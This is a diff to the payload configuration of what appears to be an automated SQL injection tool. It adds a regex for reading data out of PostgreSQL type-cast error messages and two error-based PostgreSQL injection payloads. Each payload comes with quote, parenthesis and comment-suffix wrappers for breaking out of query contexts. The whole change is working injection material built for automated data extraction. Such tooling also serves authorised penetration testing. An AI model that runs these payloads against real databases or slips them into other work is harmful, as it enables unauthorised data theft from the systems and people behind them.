@@ -60,7 +60,8 @@
   "json_keys": "(?is)Injected~(?:\\()?(?P<error_based_response>.*?)~END",
   "generic": "(?is)(?:r0oth3x49|START)~(?P<error_based_response>.*?)~END",
   "generic_errors": "(?is)['\"]?injected~(?:\\()?(?P<error_based_response>.*?)(?:\\()?~END",
-  "mssql_string": "(?is)'~(?P<error_based_response>.*?)~?'"
+  "mssql_string": "(?is)'~(?P<error_based_response>.*?)~?'",
+  "cast_error": "(?is)invalid input syntax for type (?:integer|numeric|bigint|double precision)\\s*:\\s*\"~?(?P<error_based_response>.*?)\""
  },
  "PAYLOADS_BANNER": {
   "MySQL": [
@@ -2992,6 +2993,70 @@
     }
    ],
    "error-based": [
+    {
+     "payload": "AND 1=(SELECT 'x'||668*2)::INT",
+     "comments": [
+      {
+       "pref": " ",
+       "suf": "--"
+      },
+      {
+       "pref": "' ",
+       "suf": "--"
+      },
+      {
+       "pref": "\" ",
+       "suf": "--"
+      },
+      {
+       "pref": ") ",
+       "suf": "--"
+      },
+      {
+       "pref": "') ",
+       "suf": "--"
+      },
+      {
+       "pref": "\") ",
+       "suf": "--"
+      }
+     ],
+     "title": "PostgreSQL AND error-based - WHERE or HAVING clause (compact cast)",
+     "vector": "AND 1=[INFERENCE]::INT",
+     "dbms": "PostgreSQL"
+    },
+    {
+     "payload": "AND 1=('~'||668*2)::INT",
+     "comments": [
+      {
+       "pref": " ",
+       "suf": "--"
+      },
+      {
+       "pref": "' ",
+       "suf": "--"
+      },
+      {
+       "pref": "\" ",
+       "suf": "--"
+      },
+      {
+       "pref": ") ",
+       "suf": "--"
+      },
+      {
+       "pref": "') ",
+       "suf": "--"
+      },
+      {
+       "pref": "\") ",
+       "suf": "--"
+      }
+     ],
+     "title": "PostgreSQL AND error-based - WHERE or HAVING clause (compact cast, marked)",
+     "vector": "AND 1=('~'||[INFERENCE])::INT",
+     "dbms": "PostgreSQL"
+    },
     {
      "payload": "AND 9141=CAST(((CHR(114)||CHR(48)||CHR(111)||CHR(116)||CHR(104)||CHR(51)||CHR(120)||CHR(52)||CHR(57)||CHR(126)))||1337::text||(CHR(126)||CHR(69)||CHR(78)||CHR(68)) AS NUMERIC)",
      "comments": [
